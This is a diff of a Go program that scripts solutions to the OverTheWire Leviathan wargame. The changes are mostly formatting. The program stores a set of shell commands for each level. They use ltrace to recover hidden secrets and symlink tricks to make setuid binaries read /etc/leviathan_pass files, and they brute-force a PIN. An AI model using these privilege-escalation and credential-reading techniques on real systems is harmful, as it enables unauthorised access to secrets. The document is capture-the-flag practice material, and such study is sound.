@@ -1,4 +1,4 @@
-package main // import "vimagination.zapto.org/overthewire/leviathan"
+package main
 
 import (
 	"bytes"
@@ -20,38 +20,39 @@ const (
 
 var (
 	commands = [...][]string{
-		//level 0
-		[]string{"echo -n \"Password:\";grep leviathan .backup/bookmarks.html | sed -e 's/.* the password for leviathan1 is \\([a-zA-Z0-9]*\\).*/\\1/';exit\n"},
-		//level 1
-		[]string{
+		// level 0
+		{"echo -n \"Password:\";grep leviathan .backup/bookmarks.html | sed -e 's/.* the password for leviathan1 is \\([a-zA-Z0-9]*\\).*/\\1/';exit\n"},
+		// level 1
+		{
 			"echo \"SVALUE:$(echo zzz | ltrace ./check 2>&1 | grep zzz | cut -d'\"' -f4 | tr -d '\\n')\";./check;exit\n",
 			"%s\n",
 			"echo -n \"Password:\";cat /etc/leviathan_pass/leviathan2;exit\n",
 		},
-		//level 2
-		[]string{"tmpDir=\"$(mktemp -d)\";" +
-			"chmod 777 \"$tmpDir\";" +
-			"touch \"$tmpDir/a file\";" +
-			"chmod 777 \"$tmpDir/a file\";" +
-			"ln -s /etc/leviathan_pass/leviathan3 \"$tmpDir/a\";" +
-			"chmod 777 \"$tmpDir/a\";" +
-			"echo -n \"Password:\";" +
-			"./printfile \"$tmpDir/a file\";" +
-			"rm -rf \"$tmpDir\";" +
-			"exit\n",
+		// level 2
+		{
+			"tmpDir=\"$(mktemp -d)\";" +
+				"chmod 777 \"$tmpDir\";" +
+				"touch \"$tmpDir/a file\";" +
+				"chmod 777 \"$tmpDir/a file\";" +
+				"ln -s /etc/leviathan_pass/leviathan3 \"$tmpDir/a\";" +
+				"chmod 777 \"$tmpDir/a\";" +
+				"echo -n \"Password:\";" +
+				"./printfile \"$tmpDir/a file\";" +
+				"rm -rf \"$tmpDir\";" +
+				"exit\n",
 		},
-		//level 3
-		[]string{
+		// level 3
+		{
 			"echo \"SVALUE:$(echo -e \"$(echo zzz | ltrace ./level3 2>&1 | grep zzz | cut -d'\"' -f4 | tr -d '\n')\")\";./level3;exit\n",
 			"%s\n",
 			"echo -n \"Password:\";cat /etc/leviathan_pass/leviathan4;exit\n",
 		},
-		//level 4
-		[]string{"echo -n \"Password:\";.trash/bin | tr -d ' ' | perl -lpe '$_=pack\"B*\",$_';exit\n"},
-		//level 5
-		[]string{"ln -s /etc/leviathan_pass/leviathan6 \"$(./leviathan5 | cut -d ' ' -f3)\";echo -n \"Password:\";./leviathan5;exit\n"},
-		//level 6
-		[]string{
+		// level 4
+		{"echo -n \"Password:\";.trash/bin | tr -d ' ' | perl -lpe '$_=pack\"B*\",$_';exit\n"},
+		// level 5
+		{"ln -s /etc/leviathan_pass/leviathan6 \"$(./leviathan5 | cut -d ' ' -f3)\";echo -n \"Password:\";./leviathan5;exit\n"},
+		// level 6
+		{
 			"for i in {9999..0000};do ./leviathan6 $i;done;exit\n",
 			"", // waiting for bruteforce
 			"",
